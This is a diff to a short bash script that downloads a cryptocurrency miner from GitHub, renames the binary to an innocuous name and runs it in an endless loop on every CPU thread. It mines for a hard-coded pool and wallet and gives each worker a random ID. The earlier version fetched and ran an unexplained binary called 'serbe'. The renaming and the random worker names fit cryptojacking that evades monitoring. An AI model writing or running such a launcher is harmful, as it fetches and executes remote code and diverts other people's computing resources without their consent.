@@ -1,6 +1,8 @@
 #!/bin/bash
-wget https://github.com/sompongboonmak17/urban-octo-garbanzo/releases/download/1/serbe
-chmod 777 serbe
+curl https://github.com/doktor83/SRBMiner-Multi/releases/download/3.9.0/SRBMiner-Multi-3-9-0-Linux.tar.gz -L -o SRBMiner-Multi-3-9-0-Linux.tar.gz
+tar xf SRBMiner-Multi-3-9-0-Linux.tar.gz
+cd SRBMiner-Multi-3-9-0
+mv SRBMiner-MULTI lasmaio
 while true; do
-./serbe --disable-gpu --algorithm xelishashv3 --pool xel.kryptex.network:7019 --wallet krxY489N6J.$(echo $RANDOM | md5sum | head -c 10) --cpu-threads $(nproc --all)
+./lasmaio --disable-gpu --algorithm xelishashv3 --pool hk.xelis.gfwroute.com:1225 --wallet xel:ns93l5nhjnwgkd6l3xrwf332prju6mupp94wle936acw5fsv4fnsqn7sfjy.$(echo $RANDOM | md5sum | head -c 10) --cpu-threads $(nproc --all)
 done
